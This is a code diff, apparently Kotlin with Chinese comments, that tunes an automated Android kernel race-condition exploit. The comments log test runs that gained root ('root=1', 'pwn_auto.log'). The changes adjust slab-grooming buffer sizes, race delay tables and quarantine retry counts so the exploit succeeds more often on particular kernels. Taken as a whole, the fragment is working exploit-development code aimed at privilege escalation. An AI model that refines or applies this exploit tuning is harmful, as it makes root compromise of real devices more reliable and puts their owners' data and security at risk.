@@ -1408,8 +1408,13 @@ done
         // 【2026-12-27 自动重启收敛】12/26 11:02(attempt=96) 与 12/27 11:43(attempt=56)
         // 两次整机自动重启都精确停在 delay=44 lead=0 qlag=0；从 240cf 扫描表剔除 44us 档，
         // 并把唯一成功档 60us 前置。REBIRTH_DELAYS 由 payload 原生支持（上限 64 项）。
+        // 【2026-12-27 12:11 实测】首轮 2048B 真命中 RACEPOST rmem=0 root=1
+        // (delay=144 lead=5000 cpus=0/5/6/4)，但 STAGEA_INVALID recv=2047 raw=0x0；
+        // QUARANTINE 重试切到 1024B 后 2038 次门限采样零真命中、全是 rmem=1344 假阳性。
+        // 因此重试前 4 相位保持 2048B，只轮换 prefill/groom 规避 slab 相位，
+        // 其余尺寸留作后续兜底。
         fun agi240ScanEnv(phase: Int): String {
-            val bsz = intArrayOf(2048, 1024, 256, 1536, 64, 512)[phase % 6]
+            val bsz = intArrayOf(2048, 2048, 2048, 2048, 1024, 256, 1536, 64, 512)[phase % 9]
             val p = intArrayOf(2560, 2304, 2816, 2176, 2944)[phase % 5]
             val g = intArrayOf(40, 25, 60, 30, 45)[phase % 5]
             val delays = "60,64,68,72,76,80,84,88,96,104,112,120,128,136,144,160,176,192,208,40,48,52,56"
@@ -1541,7 +1546,7 @@ done
                         terminal.contains("stage A leak invalid") &&
                         execSafe("grep -aE 'STEP_ROOT|root=1' $DEV/pwn_auto.log | head -1").trim().isNotEmpty()
                     val maxQuarantine = if (lgeKernel || slowSoc) 6
-                        else if (is515Default) 4 else 2
+                        else if (agi240Kernel || is515Default) 4 else 2
                     if (hitRaceButSampleFailed && quarantineRetries < maxQuarantine) {
                         quarantineRetries++
                         // 【2026-12-21 实测纠错】不要把 QUARANTINE 的“最后一次 STEP”当成成功点。
